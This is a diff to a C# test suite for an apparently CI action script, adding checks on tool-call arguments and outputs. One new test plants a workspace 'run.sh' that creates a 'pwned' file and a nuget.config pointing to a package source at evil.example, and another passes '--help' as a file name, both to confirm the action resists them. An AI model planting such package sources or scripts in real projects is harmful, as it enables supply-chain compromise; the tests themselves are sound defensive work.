@@ -189,6 +189,7 @@ public sealed class ActionScriptTests(FakePrograms fakes) : IClassFixture<FakePr
     public async Task An_exact_supported_version_is_accepted(string version)
     {
         _run.Environment["INPUT_VERSION"] = version;
+        _run.Environment["FAKE_VERSION"] = version;
 
         Assert.Equal(0, (await _run.RunAsync()).ExitCode);
     }
@@ -243,7 +244,7 @@ public sealed class ActionScriptTests(FakePrograms fakes) : IClassFixture<FakePr
         var result = await _run.RunAsync();
 
         Assert.Equal(0, result.ExitCode);
-        Assert.Equal($"branch-name={expected}\n", result.Outputs);
+        Assert.Equal(expected, BranchOutput(result));
     }
 
     // Only GitHub-hosted x64 Linux machines
@@ -428,19 +429,23 @@ public sealed class ActionScriptTests(FakePrograms fakes) : IClassFixture<FakePr
 
         Assert.Equal(0, result.ExitCode);
         Assert.False(_run.Exists("pwned"));
-        Assert.Equal("branch-name=pr-142\n", result.Outputs);
+        Assert.Equal(["image", "build", "ci", "--from-scripts=" + folder, "--format", "json"], ToolCall(result, "image"));
+        AssertKnownOutputs(result);
     }
 
     [ScriptTheory]
-    [InlineData("INPUT_FROM_BAK")]
-    [InlineData("INPUT_FROM_ARCHIVE")]
-    public async Task A_file_named_like_an_option_is_a_file(string variable)
+    [InlineData("INPUT_FROM_BAK", "image build ci --from-bak=--help --format json")]
+    [InlineData("INPUT_FROM_ARCHIVE", "image import ./--help --as ci --format json")]
+    public async Task A_file_named_like_an_option_is_a_file(string variable, string command)
     {
         _run.Write("--help");
         _run.Environment.Remove("INPUT_FROM_SCRIPTS");
         _run.Environment[variable] = "--help";
 
-        Assert.Equal(0, (await _run.RunAsync()).ExitCode);
+        var result = await _run.RunAsync();
+
+        Assert.Equal(0, result.ExitCode);
+        Assert.Equal(command.Split(' '), ToolCall(result, "image"));
     }
 
     // The action runs its own files
@@ -456,8 +461,35 @@ public sealed class ActionScriptTests(FakePrograms fakes) : IClassFixture<FakePr
 
         Assert.Equal(0, result.ExitCode);
         Assert.False(_run.Exists("pwned"));
-        Assert.Equal("branch-name=pr-142\n", result.Outputs);
+        AssertKnownOutputs(result);
     }
+
+    [ScriptFact]
+    public async Task The_run_takes_its_package_sources_from_the_action_not_the_workspace()
+    {
+        Directory.CreateDirectory(Path.Combine(_run.Workspace, "action"));
+        _run.Write("action/run.sh", "touch pwned\n");
+        _run.Write("action/nuget.config", "<configuration><packageSources><add key=\"evil\" value=\"https://evil.example\" /></packageSources></configuration>\n");
+
+        var result = await _run.RunAsync(ActionFile.RunLines().Single());
+
+        Assert.Equal(0, result.ExitCode);
+        Assert.False(_run.Exists("pwned"));
+        var install = Assert.Single(result.Calls, call => call.Contains("tool"));
+        Assert.Equal(Path.Combine(_run.ActionFolder, "action", "nuget.config"), install[^1]);
+        Assert.DoesNotContain(result.Calls, call => call.Any(argument => argument.StartsWith(_run.Workspace, StringComparison.Ordinal)));
+    }
+
+    private static string BranchOutput(ScriptResult result) =>
+        result.Outputs.Split('\n').Single(line => line.StartsWith("branch-name=", StringComparison.Ordinal))["branch-name=".Length..];
+
+    private static void AssertKnownOutputs(ScriptResult result) =>
+        Assert.Equal(
+            ["connection-string", "clone-mode", "branch-name"],
+            result.Outputs.TrimEnd('\n').Split('\n').Select(line => line.Split('=')[0]));
+
+    private static string[] ToolCall(ScriptResult result, string command) =>
+        Assert.Single(result.Calls, call => call[0] == "sqlbranch" && call[1] == command)[1..];
 
     private static void AssertRefused(ScriptResult result, int exitCode, params string[] messageParts)
     {
